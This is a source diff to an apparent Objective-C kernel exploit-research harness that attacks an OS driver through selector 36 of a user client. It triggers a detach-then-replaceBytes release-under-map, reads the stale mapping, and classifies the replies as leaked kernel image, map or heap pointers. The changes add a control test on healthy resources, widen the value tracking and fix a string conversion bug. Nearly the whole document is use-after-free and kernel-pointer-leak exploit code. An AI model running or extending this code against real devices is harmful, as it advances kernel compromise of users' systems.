@@ -126,7 +126,9 @@ static void p192_guards(void) {
         NSString *kf = [docs stringByAppendingPathComponent:@"p192_fillers.txt"];
         NSData *kd = [NSData dataWithContentsOfFile:kf];
         if (kd) {
-            NSString *t = [NSString stringWithUTF8String:kd.bytes] ?: @"";
+            NSString *t = [[NSString alloc] initWithData:kd encoding:NSUTF8StringEncoding] ?: @"";
+            /* v8: was stringWithUTF8String: on raw NSData bytes, which is
+               only safe if the file happens to end in a NUL. */
             int v = t.intValue;
             if (v > 0 && v <= 64) nFill = (uint32_t)v;
         }
@@ -182,6 +184,30 @@ static void p192_guards(void) {
         L(@"STOP: object-path symbols missing"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log;
     }
 
+    /* ---- v8 CONTROL ARM: what does sel36 return on a HEALTHY resource?
+       Every post-replace reply so far was a different small integer. If a
+       resource that was never detached answers the same way, that is normal
+       behaviour of this selector, not a read of anything released. Filler 0
+       was never detached; the victim is read here before its detach. ---- */
+    {
+        uint32_t ctl[2] = { fillerIds[0], rid };
+        const char *nm[2] = { "filler", "victim-before-detach" };
+        for (int c = 0; c < 2; c++) {
+            if (!ctl[c] || !rconn) continue;
+            for (int t = 0; t < 5; t++) {
+                uint64_t in[3] = { ctl[c], 0, 0x1000 };
+                uint64_t o = 0; uint32_t oc = 1; kern_return_t kr = 0;
+                if (sigsetjmp(p192_jmp, 1) == 0) {
+                    p192_in = 1;
+                    kr = callScalar(rconn, 36, in, 3, NULL, 0, &o, &oc, NULL, NULL);
+                    p192_in = 0;
+                } else { p192_in = 0; kr = -1; }
+                L([NSString stringWithFormat:@"  [ctl] sel36 %s rid=0x%x kr=0x%x out=0x%llx outCnt=%u",
+                   nm[c], ctl[c], kr, (unsigned long long)o, oc]);
+            }
+        }
+    }
+
     /* ---- S2 (self-armed): detach -> replaceBytes, SAME len (P009 law) ---- */
     L(@"--- S2: detach -> replaceBytes (the release-under-map, object path) ---");
     SYNC();
@@ -211,7 +237,7 @@ static void p192_guards(void) {
        (a) sel36 reads the freed slot (values vary / user-class) vs
        (b) sel36 reads the CURRENT +0x90 descriptor (constant size/handle).
        (b) closes the read-the-freed-slot theory and re-aims the racer. */
-    uint64_t dv[16]; uint32_t dvc[16]; uint32_t dvn = 0;
+    uint64_t dv[400]; uint32_t dvc[400]; uint32_t dvn = 0; uint32_t firstO1c = 0;
     for (int t = 0; t < 400; t++) {
         uint64_t in[3]; in[0] = rid; in[1] = 0; in[2] = 0x1000;   /* p122 law */
         uint64_t o1 = 0; uint32_t o1c = 1;
@@ -227,8 +253,14 @@ static void p192_guards(void) {
             ok36++;
             uint32_t f = 0;
             for (uint32_t i = 0; i < dvn; i++) if (dv[i] == o1) { dvc[i]++; f = 1; break; }
-            if (!f && dvn < 16) { dv[dvn] = o1; dvc[dvn] = 1; dvn++; }
-            if ((o1 >> 32) == 0xfffffe00 || (o1 >> 36) == 0xfffffff) {
+            if (!f && dvn < 400) { dv[dvn] = o1; dvc[dvn] = 1; dvn++; }
+            if (ok36 == 1) firstO1c = o1c;
+            /* kernel image band 0xfffffe00.., kernel map band 0xfffffff0..,
+               and (v8) the kernel heap band 0xffffffe0..0xffffffee, which the
+               old test did not count */
+            uint64_t hi = o1 >> 32;
+            if (hi == 0xfffffe00 || (o1 >> 36) == 0xfffffff ||
+                (hi >= 0xffffffe0 && hi <= 0xffffffee)) {
                 shaped++;
                 if (shaped <= 8) shapedVals[shaped-1] = o1;
             }
@@ -239,7 +271,8 @@ static void p192_guards(void) {
     for (int i = 0; i < 8 && shapedVals[i]; i++)
         L([NSString stringWithFormat:@"  shaped 0x%llx", (unsigned long long)shapedVals[i]]);
     L([NSString stringWithFormat:@"  distinct ok-reply values=%u (the (a)/(b) ledger)", dvn]);
-    for (uint32_t i = 0; i < dvn && i < 8; i++)
+    L([NSString stringWithFormat:@"  scalar count on the first ok reply: outCnt=%u", firstO1c]);
+    for (uint32_t i = 0; i < dvn && i < 16; i++)
         L([NSString stringWithFormat:@"  val 0x%llx x%u", (unsigned long long)dv[i], dvc[i]]);
 
     /* ---- S4: the oracle — the STALE MAP is [buf contents] ---- */
